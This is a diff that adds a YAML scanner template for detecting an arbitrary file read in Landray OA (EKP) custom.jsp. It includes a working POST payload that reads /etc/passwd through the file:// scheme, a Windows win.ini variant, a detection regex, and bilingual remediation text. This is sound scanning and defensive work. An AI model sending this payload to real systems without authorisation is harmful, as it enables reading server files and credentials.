@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-landray-custom-fileread
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: "/sys/ui/extend/varkind/custom.jsp"
+    Headers: "Content-Type: application/x-www-form-urlencoded"
+    PostData: "var={\"body\":{\"file\":\"file:///etc/passwd\"}}"
+    AdditionalParams: ''
+    Remark: "var 参数的 body.file 由 c:import 直接加载"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -100
+    Target: body
+    Condition: regex
+    Content: |-
+      root:[^:\r\n]*:0:0
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: 蓝凌EKP
+Lang:
+  - java
+Tags:
+  - file-read
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 蓝凌OA custom.jsp 任意文件读取漏洞
+    Description: |
+      蓝凌 OA（EKP）/sys/ui/extend/varkind/custom.jsp 将 var 参数中的 body.file 值直接交给 JSTL c:import 加载，可通过 file:// 协议读取服务器任意文件。
+      判定依据：读取 /etc/passwd 后响应体包含 root:x:0:0 格式的passwd 记录，只有真实读回文件才命中。
+      已知边界：部分 Windows 部署可用 file:///C:/windows/win.ini 验证。
+    Solution: |
+      删除 custom.jsp 或对 var 参数中的 file 值做协议与路径白名单校验。
+  en:
+    Name: Landray OA custom.jsp Arbitrary File Read
+    Description: |
+      custom.jsp passes the body.file value of the var parameter directly to JSTL c:import, allowing arbitrary file read via file:// URI. Detection: response contains a passwd record like root:x:0:0.
+      Known limits: on Windows deployments use file:///C:/windows/win.ini.
+    Solution: |
+      Remove custom.jsp or whitelist the file value (protocol and path).
